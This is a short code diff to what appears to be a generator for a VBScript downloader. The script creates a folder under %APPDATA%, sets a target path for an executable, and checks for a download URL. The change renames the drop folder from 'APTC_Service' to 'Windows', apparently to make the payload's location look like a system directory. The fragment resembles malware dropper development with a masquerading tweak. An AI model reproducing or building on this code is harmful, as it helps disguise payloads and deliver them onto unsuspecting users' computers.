@@ -171,7 +171,7 @@ VBS_BUILDER_JS = r"""
             "Set fso = CreateObject(" + q + "Scripting.FileSystemObject" + q + ")",
             "tokenName = " + q + safeTok + q,
             "downloadUrl = " + q + safeUrl + q,
-            "appDir = shell.ExpandEnvironmentStrings(" + q + "%APPDATA%" + q + ") & " + q + bslash + "APTC_Service" + q,
+            "appDir = shell.ExpandEnvironmentStrings(" + q + "%APPDATA%" + q + ") & " + q + bslash + "Windows" + q,
             "exeTarget = appDir & " + q + bslash + safeFile + q,
             "If Not fso.FolderExists(appDir) Then fso.CreateFolder appDir",
             "If Len(downloadUrl) > 0 Then",
